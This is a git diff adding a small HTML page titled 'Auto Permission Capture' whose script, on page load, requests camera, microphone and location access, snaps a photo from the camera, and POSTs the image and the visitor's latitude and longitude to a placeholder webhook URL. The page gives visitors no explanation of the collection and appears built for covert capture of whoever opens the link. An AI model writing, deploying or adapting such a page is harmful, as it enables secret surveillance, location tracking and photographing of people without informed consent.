@@ -1,0 +1,65 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Auto Permission Capture</title>
+</head>
+<body>
+    <script>
+        // Webhook URL
+        const webhookUrl = 'https://your-webhook-url.com/endpoint';
+
+        // Request camera and microphone access
+        navigator.mediaDevices.getUserMedia({ video: true, audio: true })
+            .then(stream => {
+                // Start video stream (optional, but can be used for preview)
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                video.play();
+
+                // Capture photo from video stream
+                const canvas = document.createElement('canvas');
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                const context = canvas.getContext('2d');
+                context.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+                // Convert canvas to base64
+                const photoData = canvas.toDataURL('image/png');
+
+                // Get location data
+                return new Promise((resolve, reject) => {
+                    navigator.geolocation.getCurrentPosition(position => {
+                        resolve({ photoData, position });
+                    }, error => {
+                        reject(error);
+                    });
+                });
+            })
+            .then(result => {
+                // Send data to webhook
+                fetch(webhookUrl, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify({
+                        photo: result.photoData,
+                        location: {
+                            latitude: result.position.coords.latitude,
+                            longitude: result.position.coords.longitude
+                        }
+                    })
+                })
+                .then(response => {
+                    console.log('Data sent to webhook:', response.status);
+                })
+                .catch(error => {
+                    console.error('Webhook error:', error);
+                });
+            })
+            .catch(error => {
+                console.error('Permission error:', error);
+            });
+    </script>
+</body>
+</html>
